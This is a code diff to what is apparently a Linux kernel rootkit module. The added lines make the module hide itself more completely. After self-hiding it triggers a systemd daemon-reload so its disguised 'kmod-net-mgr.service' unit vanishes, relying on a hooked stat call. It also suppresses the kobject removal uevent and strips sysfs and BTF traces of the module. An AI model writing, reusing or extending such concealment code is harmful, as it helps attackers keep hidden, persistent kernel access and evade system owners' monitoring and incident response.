@@ -1,7 +1,13 @@
 #include "../include/hide_module.h"
+#include "../include/selfdefense.h"  /* nch_mod_kobj extern */
 #include "../ftrace/hook_helper.h"
 #include <linux/uaccess.h>
 #include <linux/btf.h>
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,18,0)
+#include <linux/umh.h>
+#else
+#include <linux/kmod.h>
+#endif
 
 notrace void module_hide_mod_tree(void);
 #define MODULE_HIDE_DELAY_MS 20
@@ -15,6 +21,17 @@ static DECLARE_DELAYED_WORK(hide_work, module_hide_deferred_work);
 static void module_hide_deferred_work(struct work_struct *work)
 {
     module_hide_current();
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,1,0)
+    /* After self-hide: reload systemd so kmod-net-mgr.service is gone from D-Bus.
+     * Our stat hook returns ENOENT for the unit file, so daemon-reload removes it
+     * from memory — systemctl list-units no longer shows the blank row. */
+    {
+        static char *argv_sd[] = { "/usr/bin/systemctl", "daemon-reload", NULL };
+        static char *envp_sd[] = { "HOME=/",
+                                   "PATH=/usr/sbin:/usr/bin:/sbin:/bin", NULL };
+        call_usermodehelper(argv_sd[0], argv_sd, envp_sd, UMH_NO_WAIT);
+    }
+#endif
 }
 
 static void __remove_btf_sysfs(struct module *mod)
@@ -168,6 +185,10 @@ notrace void module_hide_current(void)
 
     hider_state.saved_list_pos = mod->list.prev;
     hider_state.saved_parent = mod->mkobj.kobj.parent;
+    /* v8.12 (SD-8): capture kobject address before sysfs removal so
+     * hook_kobject_uevent_env can suppress the KOBJ_REMOVE event that
+     * kobject_del fires inside __remove_from_sysfs. */
+    WRITE_ONCE(nch_mod_kobj, &mod->mkobj.kobj);
 
     __remove_from_sysfs(mod);
     __remove_btf_sysfs(mod);   /* v8.6 (MP-2): before name sanitize */
